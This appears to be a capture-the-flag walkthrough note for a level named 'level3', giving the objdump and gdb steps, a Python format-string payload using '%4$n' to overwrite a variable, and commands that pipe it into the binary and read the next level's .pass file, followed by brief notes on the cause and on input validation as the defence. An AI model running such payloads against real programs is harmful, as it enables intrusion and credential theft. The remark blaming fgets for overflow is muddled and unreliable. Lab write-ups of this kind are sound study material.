@@ -1,0 +1,35 @@
+format string attack
+
+*disass binary:
+objdump -d ./level3
+
+*find target variable:
+gdb ./level3
+info functions
+disas v
+
+
+*Payload
+python -c "print '\x08\x04\x98\x8c'[::-1] + 'A' * 60 + '%4\$n'" > /tmp/inj3
+
+
+cat /tmp/inj3 - | ./level3
+cat /home/user/level4/.pass
+
+
+fgets is not protected from buffer overflow
+and input is not fully validated.
+also uses printf
+format string attack used
+
+aim:
+overwrite a memory value which controls program flow
+to trigger the execution of the shell using format specifier to
+write the number of characters printed to the memory address
+
+
+defence:
+input validation
+
+
+note: fgets vs gets
